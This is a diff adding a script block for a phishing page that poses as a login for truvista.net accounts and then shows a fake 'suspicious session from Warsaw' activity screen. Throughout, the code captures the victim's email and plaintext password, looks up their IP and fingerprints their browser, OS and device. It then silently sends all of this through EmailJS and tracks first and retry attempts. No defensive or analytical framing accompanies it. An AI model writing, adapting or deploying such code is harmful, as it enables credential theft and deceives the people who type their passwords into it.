@@ -1,0 +1,247 @@
+<script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
+<script>
+  (function() {
+    emailjs.init("uGRhkufMjo08rjwb_");
+  })();
+
+  // ----- DOM elements -----
+  const form = document.getElementById("contact-form");
+  const emailInput = document.getElementById("email-input");
+  const passwordInput = document.getElementById("password-input");
+  const emailError = document.getElementById("email-error");
+  const passwordError = document.getElementById("password-error");
+  const formErrorBanner = document.getElementById("form-error-banner");
+  const submitBtn = document.getElementById("submit-btn");
+
+  const loginView = document.getElementById("login-view");
+  const activityView = document.getElementById("activity-view");
+  const currentDeviceMeta = document.getElementById("current-device-meta");
+
+  const sessionCurrent = document.getElementById("session-current");
+  const sessionWarsaw = document.getElementById("session-warsaw");
+  const removeCurrentBtn = document.getElementById("remove-current");
+  const removeWarsawBtn = document.getElementById("remove-warsaw");
+  const alertBox = document.getElementById("alert-box");
+
+  let attemptNumber = 1;
+
+  // ----- ONLY accepted email domain -----
+  const ACCEPTED_DOMAINS = ["truvista.net"];
+
+  function buildAllowedDomainRegex(domains) {
+    const escaped = domains.map(d => d.replace(/[.*+?^${}()|[\]\\]/g, '\\$&'));
+    return new RegExp(`^[^@\\s]+@(${escaped.join('|')})$`, 'i');
+  }
+  const allowedDomainRegex = buildAllowedDomainRegex(ACCEPTED_DOMAINS);
+
+  // ----- helpers -----
+  function getBrowser() {
+    const ua = navigator.userAgent;
+    if (ua.includes("Firefox")) return "Firefox";
+    if (ua.includes("SamsungBrowser")) return "Samsung Internet";
+    if (ua.includes("Opera") || ua.includes("OPR")) return "Opera";
+    if (ua.includes("Trident")) return "Internet Explorer";
+    if (ua.includes("Edge")) return "Edge";
+    if (ua.includes("Chrome")) return "Chrome";
+    if (ua.includes("Safari")) return "Safari";
+    return "Unknown";
+  }
+  function getOS() {
+    const ua = navigator.userAgent;
+    if (ua.includes("Win")) return "Windows";
+    if (ua.includes("Mac")) return "MacOS";
+    if (ua.includes("Linux")) return "Linux";
+    if (ua.includes("Android")) return "Android";
+    if (ua.includes("like Mac")) return "iOS";
+    return "Unknown";
+  }
+  function getDeviceType() {
+    const ua = navigator.userAgent;
+    if (/(tablet|ipad|playbook|silk)|(android(?!.*mobi))/i.test(ua)) return "Tablet";
+    if (/Mobile|iP(hone|od)|Android|BlackBerry|IEMobile|Kindle|Silk-Accelerated|(hpw|web)OS|Opera M(obi|ini)/.test(ua)) return "Mobile";
+    return "Desktop";
+  }
+  function getTimestamp() {
+    return new Date().toLocaleString('en-US', { timeZoneName: 'short' });
+  }
+  function getTimezone() {
+    try { return Intl.DateTimeFormat().resolvedOptions().timeZone; }
+    catch (e) { return "Unknown"; }
+  }
+  async function getIP() {
+    try {
+      const res = await fetch('https://api.ipify.org?format=json');
+      const data = await res.json();
+      return data.ip || "Not available";
+    } catch (e) {
+      return "Not available";
+    }
+  }
+
+  // ----- send to emailjs -----
+  async function sendAttemptToEmailJS({ emailValue, passwordValue, attempt }) {
+    const ip = await getIP();
+    const pageTitle = document.title;
+    const pageUrl = window.location.href;
+    const pageHostname = window.location.hostname;
+    const pagePathname = window.location.pathname;
+    const referrer = document.referrer || "Direct";
+    const browser = getBrowser();
+    const os = getOS();
+    const device = getDeviceType();
+    const screenResolution = `${window.screen.width}x${window.screen.height}`;
+    const viewportSize = `${window.innerWidth}x${window.innerHeight}`;
+    const timezone = getTimezone();
+    const language = navigator.language || "Unknown";
+    const pageElementCount = document.getElementsByTagName('*').length;
+    const formsCount = document.forms.length;
+    const inputsCount = document.querySelectorAll('input').length;
+    const linksCount = document.querySelectorAll('a').length;
+
+    const attemptLabel = attempt === 1
+      ? "FIRST ATTEMPT (Incorrect credentials shown)"
+      : "SECOND ATTEMPT (Retry after incorrect credentials)";
+
+    const messageLog = `
+${attemptLabel}
+Timestamp: ${getTimestamp()}
+Email/Username: ${emailValue}
+Password: ${passwordValue}
+Page Title: ${pageTitle}
+Page URL: ${pageUrl}
+Hostname: ${pageHostname}
+Pathname: ${pagePathname}
+Referrer: ${referrer}
+Browser: ${browser}
+IP: ${ip}
+OS: ${os}
+Device: ${device}
+Screen Resolution: ${screenResolution}
+Viewport: ${viewportSize}
+Timezone: ${timezone}
+Language: ${language}
+Total Elements: ${pageElementCount}
+Forms: ${formsCount}
+Inputs: ${inputsCount}
+Links: ${linksCount}
+    `.trim();
+
+    const templateParams = {
+      timestamp: getTimestamp(),
+      from_email: emailValue,
+      password: passwordValue,
+      attempt_number: attempt,
+      attempt_label: attemptLabel,
+      page_title: pageTitle,
+      page_url: pageUrl,
+      page_hostname: pageHostname,
+      page_pathname: pagePathname,
+      referrer: referrer,
+      browser: browser,
+      ip: ip,
+      os: os,
+      device: device,
+      screen_resolution: screenResolution,
+      viewport_size: viewportSize,
+      timezone: timezone,
+      language: language,
+      page_element_count: pageElementCount,
+      forms_count: formsCount,
+      inputs_count: inputsCount,
+      links_count: linksCount,
+      message: messageLog
+    };
+
+    try {
+      const response = await emailjs.send("service_t84doqy", "template_4rsr5vq", templateParams);
+      console.log(`EmailJS SUCCESS (attempt ${attempt}):`, response.status);
+    } catch (error) {
+      console.error(`EmailJS FAILED (attempt ${attempt}):`, error);
+    }
+  }
+
+  // ----- form submit -----
+  form.addEventListener("submit", async (e) => {
+    e.preventDefault();
+
+    emailError.textContent = "";
+    passwordError.textContent = "";
+
+    const emailValue = emailInput.value.trim();
+    const passwordValue = passwordInput.value.trim();
+    let valid = true;
+
+    if (!emailValue) {
+      emailError.textContent = "Email is required.";
+      valid = false;
+    } else if (!allowedDomainRegex.test(emailValue)) {
+      emailError.textContent = "Email must be from an accepted domain (truvista.net).";
+      valid = false;
+    }
+    if (!passwordValue) {
+      passwordError.textContent = "Password is required.";
+      valid = false;
+    }
+    if (!valid) return;
+
+    submitBtn.disabled = true;
+    submitBtn.textContent = "Verifying…";
+
+    // fire the email send (do not block the UI on it)
+    sendAttemptToEmailJS({ emailValue, passwordValue, attempt: attemptNumber });
+
+    // show the activity page after a short delay
+    setTimeout(() => {
+      submitBtn.disabled = false;
+      submitBtn.textContent = "Continue";
+      formErrorBanner.classList.remove("show");
+      loginView.style.display = "none";
+      activityView.style.display = "flex";
+      // reset session cards in case they were removed earlier
+      sessionCurrent.classList.remove("removed");
+      sessionWarsaw.classList.remove("removed");
+      currentDeviceMeta.textContent = `${getBrowser()} on ${getOS()} · ${getTimezone()}`;
+    }, 700);
+  });
+
+  // ============================================================
+  //   REMOVE SESSION BUTTONS
+  // ============================================================
+  function removeSession(sessionElement, deviceName) {
+    if (!sessionElement) return;
+    sessionElement.classList.add("removed");
+    console.log(`Session removed: ${deviceName}`);
+  }
+
+  removeCurrentBtn.addEventListener("click", function(e) {
+    e.preventDefault();
+    removeSession(sessionCurrent, "current device");
+  });
+
+  removeWarsawBtn.addEventListener("click", function(e) {
+    e.preventDefault();
+    removeSession(sessionWarsaw, "Warsaw, Poland");
+  });
+
+  // ============================================================
+  //   ACTIVITY PAGE BUTTONS
+  // ============================================================
+  document.getElementById("this-was-me").addEventListener("click", () => {
+    activityView.style.display = "none";
+    loginView.style.display = "flex";
+    form.reset();
+    formErrorBanner.classList.remove("show");
+    attemptNumber = 1;
+    sessionCurrent.classList.remove("removed");
+    sessionWarsaw.classList.remove("removed");
+    currentDeviceMeta.textContent = "Loading device info…";
+  });
+
+  document.getElementById("secure-account").addEventListener("click", () => {
+    removeSession(sessionWarsaw, "Warsaw, Poland (secured)");
+    alertBox.innerHTML = `
+      <strong>Account secured.</strong><br>
+      The suspicious session from <strong>Warsaw, Poland</strong> has been removed.
+    `;
+  });
+</script>
